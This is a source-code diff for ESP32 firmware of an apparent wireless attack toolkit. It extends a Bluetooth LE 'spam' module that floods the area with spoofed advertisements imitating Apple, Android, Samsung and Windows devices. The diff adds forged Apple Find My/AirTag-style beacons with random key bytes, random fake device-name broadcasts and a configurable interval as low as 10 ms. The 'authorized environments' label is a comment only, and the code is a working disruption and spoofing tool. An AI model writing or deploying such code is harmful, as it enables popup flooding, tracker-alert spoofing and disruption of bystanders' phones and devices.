@@ -15,6 +15,7 @@
 #include "host/util/util.h"
 
 #include "chimera_radio.h"
+#include "chimera_settings.h"
 #include "mod_ble_scan.h"
 
 #define SPAM_TASK_STACK 3072
@@ -39,7 +40,7 @@ void mod_ble_spam_get_status(mod_ble_spam_status_t *out)
 
 void mod_ble_spam_configure(uint8_t mode, uint16_t secs)
 {
-    s_mode = (mode <= 4) ? mode : 0;
+    s_mode = (mode <= 6) ? mode : 0;
     s_secs = secs;
     portENTER_CRITICAL(&s_lock);
     s_st.mode = s_mode;
@@ -93,6 +94,16 @@ static size_t build_payload(int brand, uint8_t *p, size_t cap)
         }
         return 14;
     }
+    if (brand == 5) {
+        /* Apple Find My / AirTag 风格：company 0x004C, type 0x12, len 0x19（随机密钥部分） */
+        p[0] = 0x4C; p[1] = 0x00;
+        p[2] = 0x12; p[3] = 0x19;
+        p[4] = 0x00; p[5] = 0x00;
+        for (int i = 6; i < 28; i++) {
+            p[i] = (uint8_t)(esp_random() & 0xffu);
+        }
+        return 28;
+    }
     /* 随机厂商 */
     for (int i = 0; i < 18; i++) {
         p[i] = (uint8_t)(esp_random() & 0xffu);
@@ -137,21 +148,48 @@ static void spam_task(void *arg)
     int64_t end_us = s_secs ? (esp_timer_get_time() + (int64_t)s_secs * 1000000LL) : 0;
     bool adv_on = false;
     int idx = 0;
-    uint8_t payload[26];
+    uint8_t payload[28];
+
+    chimera_settings_t sc;
+    chimera_settings_load(&sc);
+    uint16_t spam_ms = (sc.ble_spam_ms >= 10 && sc.ble_spam_ms <= 1000) ? sc.ble_spam_ms : 100;
 
     while (!s_cancel && (end_us == 0 || esp_timer_get_time() < end_us)) {
-        int brand = (s_mode == 0) ? (idx % 5) : (int)((s_mode - 1) % 5);
+        int brand;
+        if (s_mode == 0) {
+            brand = idx % 5;
+        } else if (s_mode == 5) {
+            brand = 5; /* AirTag / FindMy 风格 */
+        } else if (s_mode == 6) {
+            brand = 6; /* 随机设备名广播 */
+        } else {
+            brand = (int)((s_mode - 1) % 5);
+        }
         idx++;
 
-        size_t plen = build_payload(brand, payload, sizeof(payload));
-        if (plen > 26) {
-            plen = 26;
-        }
         struct ble_hs_adv_fields fields;
         memset(&fields, 0, sizeof(fields));
         fields.flags = BLE_HS_ADV_F_DISC_GEN | BLE_HS_ADV_F_BREDR_UNSUP;
-        fields.mfg_data = payload;
-        fields.mfg_data_len = (uint8_t)plen;
+        char dev_name[26];
+        if (brand == 6) {
+            static const char *const names[] = {
+                "AirPods Pro", "JBL Flip 6", "Mi Band 8", "Galaxy Buds3", "SoundCore 3",
+                "Car Multimedia", "BLE Keyboard", "Smart Watch", "Pixel Buds", "ThinkPad Mouse",
+                "Redmi Buds 5", "FreeBuds 6i",
+            };
+            int ni = (int)(esp_random() % (sizeof(names) / sizeof(names[0])));
+            snprintf(dev_name, sizeof(dev_name), "%s-%02X", names[ni], (unsigned)(esp_random() & 0xffu));
+            fields.name = (const uint8_t *)dev_name;
+            fields.name_len = (uint8_t)strlen(dev_name);
+            fields.name_is_complete = 1;
+        } else {
+            size_t plen = build_payload(brand, payload, sizeof(payload));
+            if (plen > 28) {
+                plen = 28;
+            }
+            fields.mfg_data = payload;
+            fields.mfg_data_len = (uint8_t)plen;
+        }
 
         if (adv_on) {
             (void)ble_gap_adv_stop();
@@ -169,7 +207,7 @@ static void spam_task(void *arg)
         } else {
             s_st.errors++;
         }
-        vTaskDelay(pdMS_TO_TICKS(100));
+        vTaskDelay(pdMS_TO_TICKS(spam_ms));
     }
 
     if (adv_on) {
@@ -197,15 +235,15 @@ fail:
 
 static esp_err_t spam_run(int argc, char **argv)
 {
-    /* CLI: run ble.spam [mode 0-4] [secs] [--authorized] */
+    /* CLI: run ble.spam [mode 0-6] [secs] [--authorized] */
     if (argc >= 1 && argv[0][0] >= '0' && argv[0][0] <= '9') {
         long mode = strtol(argv[0], NULL, 10);
         long secs = s_secs;
         if (argc >= 2 && argv[1][0] >= '0' && argv[1][0] <= '9') {
             secs = strtol(argv[1], NULL, 10);
         }
-        if (mode < 0 || mode > 4 || secs < 0 || secs > 3600) {
-            printf("usage: run ble.spam [mode 0-4] [secs] [--authorized]\n");
+        if (mode < 0 || mode > 6 || secs < 0 || secs > 3600) {
+            printf("usage: run ble.spam [mode 0-6] [secs] [--authorized]\n");
             return ESP_ERR_INVALID_ARG;
         }
         mod_ble_spam_configure((uint8_t)mode, (uint16_t)secs);
@@ -258,7 +296,7 @@ static esp_err_t spam_status(char *out, size_t out_len)
 
 const chimera_tool_t chimera_tool_ble_spam = {
     .name = "ble.spam",
-    .summary = "BLE 广播刷屏（Apple/Android/Samsung/Windows 混合，仅授权环境）",
+    .summary = "BLE 广播刷屏（Apple/Android/Samsung/Windows/AirTag/随机名，mode 0-6，仅授权环境）",
     .category = CHIMERA_CAT_BLE,
     .caps = CHIMERA_CAP_BLE | CHIMERA_CAP_ACTIVE,
     .init = NULL,
